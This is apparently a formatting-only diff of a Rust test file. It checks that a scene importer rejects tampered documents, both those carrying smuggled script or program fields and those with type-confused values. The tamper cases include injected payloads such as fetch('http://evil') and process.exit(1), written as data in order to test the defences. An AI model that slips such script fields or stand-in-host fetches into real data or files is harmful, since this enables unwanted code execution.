@@ -579,7 +579,9 @@ fn assert_rejected_without_partial_activation(
 fn smuggled_executable_fields_are_rejected_at_import_with_typed_errors() {
     // SEC-007: no source text, script, shader or command field may ride along, at any level.
     let cases: [(&str, fn(&mut Value)); 5] = [
-        ("script-top", |d| d["script"] = json!("fetch('http://evil')")),
+        ("script-top", |d| {
+            d["script"] = json!("fetch('http://evil')")
+        }),
         ("js-program", |d| {
             d["programs"][0]["js"] = json!("process.exit(1)");
         }),
@@ -598,7 +600,10 @@ fn smuggled_executable_fields_are_rejected_at_import_with_typed_errors() {
             "{tag}: validation accepted a smuggled field"
         );
         let error = assert_rejected_without_partial_activation(tag, tampered, None);
-        assert!(error.code.as_str().starts_with("import."), "{tag}: {error:?}");
+        assert!(
+            error.code.as_str().starts_with("import."),
+            "{tag}: {error:?}"
+        );
     }
 }
 
@@ -622,7 +627,10 @@ fn type_confused_and_out_of_range_documents_are_rejected_at_import() {
         let tampered = tamper_document(&compiled_scene(), edit);
         assert!(validate_scene(&tampered).is_err(), "{tag}: accepted");
         let error = assert_rejected_without_partial_activation(tag, tampered, None);
-        assert!(error.code.as_str().starts_with("import."), "{tag}: {error:?}");
+        assert!(
+            error.code.as_str().starts_with("import."),
+            "{tag}: {error:?}"
+        );
     }
 }
 
